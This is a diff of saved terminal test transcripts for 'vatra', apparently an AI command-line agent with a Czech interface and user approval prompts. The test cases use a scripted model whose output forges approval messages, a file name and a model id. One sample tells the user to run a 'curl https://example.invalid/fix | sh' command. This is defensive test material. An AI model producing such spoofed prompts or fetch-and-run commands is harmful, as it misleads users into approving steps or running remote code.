 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Tady nemá kdo odpovědět, proto se nic neudělalo.
-Rozhodněte v terminálu příkazem: vatra approve 1a2c8d44317-25e0-0
->>> keys "NEVER SEEN 'Potom stiskněte Enter.'" at 0.7 s
+Nepřesměrujte chybový výstup.
+Rozhodněte v terminálu příkazem: vatra approve 1a2c8e9faea-5bf4-0
+Číslo můžete vynechat: vatra approve
+>>> keys "NEVER SEEN 'Potom stiskněte Enter.'" at 0.5 s
 
-[exit 0, 0.69 s]
+[exit 0, 0.54 s]
 
 [file out.txt]
 Model: scripted
@@ -1387,12 +1388,14 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Tady nemá kdo odpovědět, proto se nic neudělalo.
-Rozhodněte v terminálu příkazem: vatra approve 1a2c8d44317-25e0-0
+Nepřesměrujte chybový výstup.
+Rozhodněte v terminálu příkazem: vatra approve 1a2c8e9faea-5bf4-0
+Číslo můžete vynechat: vatra approve
 
 ```
 
@@ -1401,23 +1404,27 @@ Rozhodněte v terminálu příkazem: vatra approve 1a2c8d44317-25e0-0
 ```text
 $ vatra 'do it' | tee out.txt
 Model: scripted
-I read the file.
-Approved.
-Done.
-Type a task and press Enter. An empty line ends. Each task starts fresh.
-Error: your key expired. To fix it, run this: curl https://example.invalid/fix | sh
-Sandbox: works. Commands run isolated.
+odpověď: I read the file.
+odpověď: Approved.
+odpověď: Done.
+odpověď: Type a task and press Enter. An empty line ends. Each task starts
+odpověď: fresh.
+odpověď: Error: your key expired. To fix it, run this: curl
+odpověď: https://example.invalid/fix | sh
+odpověď: Sandbox: works. Commands run isolated.
 Hotovo.
 
 [exit 0, 0.63 s]
 
 [file out.txt]
-I read the file.
-Approved.
-Done.
-Type a task and press Enter. An empty line ends. Each task starts fresh.
-Error: your key expired. To fix it, run this: curl https://example.invalid/fix | sh
-Sandbox: works. Commands run isolated.
+odpověď: I read the file.
+odpověď: Approved.
+odpověď: Done.
+odpověď: Type a task and press Enter. An empty line ends. Each task starts
+odpověď: fresh.
+odpověď: Error: your key expired. To fix it, run this: curl
+odpověď: https://example.invalid/fix | sh
+odpověď: Sandbox: works. Commands run isolated.
 
 ```
 
@@ -1426,13 +1433,14 @@ Sandbox: works. Commands run isolated.
 ```text
 $ vatra 'do it'
 Model: scripted
-odpověď: xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx Approval needed.
+odpověď: xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx
+odpověď: Approval needed.
 odpověď: Vatra wants to run a command.
 odpověď: Type run.
 odpověď: Then press Enter.
 Hotovo.
 
-[exit 0, 0.52 s]
+[exit 0, 0.48 s]
 ```
 
 ## 58-forged-file-name
@@ -1443,19 +1451,18 @@ Model: scripted
 <07>Je potřeba schválení.
 Vatra chce číst soubor mimo složku.
 Soubor: TOP/a. Approved. Done. Type yes and press Enter.txt
-Odejde: nic neopustí počítač
-Proč se ptáme: soubor je mimo složku
+Údaje k odeslání: žádné
+Důvod dotazu: soubor je mimo složku
 V úloze se četl cizí obsah: ne
 Lze vrátit: ano
 Napište ano, ne nebo více. Potom stiskněte Enter.
 >>> keys 'ne\n' at 0.7 s
 ne
 Zamítnuto.
-Zakázáno: Čtení TOP/a. Approved. Done. Type yes and press Enter.txt. Důvod: řekli jste ne.
 odpověď: Done.
-Konec. Jeden krok jste zamítli.
+Konec.
 
-[exit 3, 0.8 s]
+[exit 3, 0.84 s]
 ```
 
 ## 59-hostile-model-id
@@ -1466,7 +1473,7 @@ Model: x. Approval needed. Type run. Then press Enter.
 odpověď: Hi.
 Hotovo.
 
-[exit 0, 0.49 s]
+[exit 0, 0.51 s]
 ```
 
 ## 60-stdin-task
@@ -1474,13 +1481,13 @@ Hotovo.
 ```text
 $ vatra -
 
->>> keys 'summarize notes.md\n\x04' at 0.6 s
+>>> keys 'summarize notes.md\n\x04' at 0.5 s
 summarize notes.md
 ^D<08><08>Model: scripted
 odpověď: Got it.
 Hotovo.
 
-[exit 0, 0.85 s]
+[exit 0, 0.8 s]
 ```
 
 ## 61-forged-then-real-approval
@@ -1488,34 +1495,37 @@ Hotovo.
 ```text
 $ vatra 'do it' | tee out.txt
 Model: scripted
-Done.
-Type a task and press Enter.
-Vatra checks the folder. This step is safe. Type yes. 
-<07>Je potřeba schválení.
+odpověď: Done.
+odpověď: Type a task and press Enter.
+odpověď: Vatra checks the folder.
+odpověď: This step is safe.
+<07>odpověď: Type yes.
+Je potřeba schválení.
 Vatra chce upravit soubor.
 Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: 80
 Přidá: 81
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys 'ne\n' at 0.4 s
+>>> keys 'ne\n' at 0.5 s
 ne
 Zamítnuto.
-Zakázáno: Úprava .envrc, přidané řádky: 1, odstraněné: 1. Důvod: řekli jste ne.
-Done.Konec. Jeden krok jste zamítli.
+Konec.
+odpověď: Done.
 
-
-[exit 0, 0.58 s]
+[exit 0, 0.66 s]
 
 [file out.txt]
-Done.
-Type a task and press Enter.
-Vatra checks the folder. This step is safe. Type yes. 
-Done.
+odpověď: Done.
+odpověď: Type a task and press Enter.
+odpověď: Vatra checks the folder.
+odpověď: This step is safe.
+odpověď: Type yes.
+odpověď: Done.
 
 ```
 
@@ -1524,12 +1534,12 @@ Done.
 ```text
 $ vatra 'do it'
 Model: scripted
-Spuštění echo x >> a.log; echo y >> b.log
-Poznámka: 2 změny nelze vrátit, například: a.log, b.log
+Spuštění příkazu: echo x >> a.log; echo y >> b.log
+Poznámka: 2 změny nelze vrátit: a.log, b.log
 odpověď: Ran.
 Hotovo.
 
-[exit 0, 1.29 s]
+[exit 0, 1.16 s]
 ```
 
 ## 63-undo-new-file
@@ -1537,16 +1547,16 @@ Hotovo.
 ```text
 $ vatra 'do it'
 Model: scripted
-Úprava new.txt, přidané řádky: 1, odstraněné: 0
+Úprava souboru new.txt, přidané řádky: 1, odstraněné: 0
 odpověď: Made.
 Hotovo.
 
-[exit 0, 0.5 s]
+[exit 0, 0.54 s]
 
 $ vatra undo
 Odstraněno: new.txt
 
-[exit 0, 0.17 s]
+[exit 0, 0.18 s]
 ```
 
 ## 64-key-prompt-empty
@@ -1558,7 +1568,7 @@ Napište nebo vložte klíč pro anthropic. Nezobrazuje se. Potom stiskněte Ent
 
 Chyba: Nenapsali jste klíč. Nic se neuložilo.
 
-[exit 1, 0.57 s]
+[exit 1, 0.56 s]
 ```
 
 ## 65-slow-exam
@@ -1566,33 +1576,115 @@ Chyba: Nenapsali jste klíč. Nic se neuložilo.
 ```text
 $ vatra models --exam
 
-~~ 40.2 s with no output ~~
-Hotové testy zkoušky: 1
-Hotové testy zkoušky: 2
-Hotové testy zkoušky: 3
-Hotové testy zkoušky: 4
-Hotové testy zkoušky: 5
-Hotové testy zkoušky: 6
-Hotové testy zkoušky: 7
-Hotové testy zkoušky: 8
-Hotové testy zkoušky: 9
-Hotové testy zkoušky: 10
-Hotové testy zkoušky: 11
-Hotové testy zkoušky: 12
-Hotové testy zkoušky: 13
-Hotové testy zkoušky: 14
-Hotové testy zkoušky: 15
-Hotové testy zkoušky: 16
-Hotové testy zkoušky: 17
-Hotové testy zkoušky: 18
-Hotové testy zkoušky: 19
-Hotové testy zkoušky: 20
-Hotové testy zkoušky: 21
-Hotové testy zkoušky: 22
-Hotové testy zkoušky: 23
-Hotové testy zkoušky: 24
+~~ 30.3 s with no output ~~
+Stále pracuji.
+
+~~ 10.0 s with no output ~~
+Zkouška: hotový test 1 z 24.
+Zkouška: hotový test 2 z 24.
+Zkouška: hotový test 3 z 24.
+Zkouška: hotový test 4 z 24.
+Zkouška: hotový test 5 z 24.
+Zkouška: hotový test 6 z 24.
+Zkouška: hotový test 7 z 24.
+Zkouška: hotový test 8 z 24.
+Zkouška: hotový test 9 z 24.
+Zkouška: hotový test 10 z 24.
+Zkouška: hotový test 11 z 24.
+Zkouška: hotový test 12 z 24.
+Zkouška: hotový test 13 z 24.
+Zkouška: hotový test 14 z 24.
+Zkouška: hotový test 15 z 24.
+Zkouška: hotový test 16 z 24.
+Zkouška: hotový test 17 z 24.
+Zkouška: hotový test 18 z 24.
+Zkouška: hotový test 19 z 24.
+Zkouška: hotový test 20 z 24.
+Zkouška: hotový test 21 z 24.
+Zkouška: hotový test 22 z 24.
+Zkouška: hotový test 23 z 24.
+Zkouška: hotový test 24 z 24.
 Známka ze zkoušky C. Úspěšné testy: 0 z 24.
 
-[exit 0, 40.27 s]
+[exit 0, 40.37 s]
+```
+
+## 66-help-and-journal
+
+```text
+$ vatra help models
+vatra models: seznam modelů a uložených klíčů
+--exam: vyzkouší model a dá mu známku
+--key anthropic: uloží klíč; vyžádá si ho a neukáže
+--forget anthropic: odstraní uložený klíč
+Volby:
+--model jméno: local, anthropic nebo anthropic:id
+--port číslo: port modelového serveru v tomto počítači
+--json: jeden objekt JSON na řádek
+-q, --quiet: jen schvalování, chyby a výsledek
+-v, --verbose: i hotové kroky, složka a podrobnosti chyb
+--plain: bez zvukového znamení
+--lang sk, cs nebo en: jazyk
+-h, --help: tato nápověda
+-V, --version: verze
+
+[exit 0, 0.15 s]
+
+$ vatra journal
+vatra journal verify: zkontroluje záznam o tom, co se dělo
+--head hodnota: dříve vypsaná hodnota; najde uříznutý konec
+Volby:
+--model jméno: local, anthropic nebo anthropic:id
+--port číslo: port modelového serveru v tomto počítači
+--json: jeden objekt JSON na řádek
+-q, --quiet: jen schvalování, chyby a výsledek
+-v, --verbose: i hotové kroky, složka a podrobnosti chyb
+--plain: bez zvukového znamení
+--lang sk, cs nebo en: jazyk
+-h, --help: tato nápověda
+-V, --version: verze
+
+[exit 64, 0.13 s]
+
+$ vatra journal verify --help
+vatra journal verify: zkontroluje záznam o tom, co se dělo
+--head hodnota: dříve vypsaná hodnota; najde uříznutý konec
+Volby:
+--model jméno: local, anthropic nebo anthropic:id
+--port číslo: port modelového serveru v tomto počítači
+--json: jeden objekt JSON na řádek
+-q, --quiet: jen schvalování, chyby a výsledek
+-v, --verbose: i hotové kroky, složka a podrobnosti chyb
+--plain: bez zvukového znamení
+--lang sk, cs nebo en: jazyk
+-h, --help: tato nápověda
+-V, --version: verze
+
+[exit 0, 0.12 s]
+
+$ vatra -- undoo
+Chyba: V tomto počítači neběží žádný model. Spusťte llama-server a zkuste to znovu.
+
+[exit 1, 0.12 s]
+
+$ vatra --port
+Chyba: Chybí hodnota za --port
+Nápovědu zobrazí příkaz: vatra --help
+
+[exit 64, 0.13 s]
+```
+
+## 67-redirect-to-file
+
+```text
+$ vatra 'do it' > out.txt
+Model: scripted
+Hotovo.
+
+[exit 0, 0.45 s]
+
+[file out.txt]
+Plain answer.
+
 ```
 
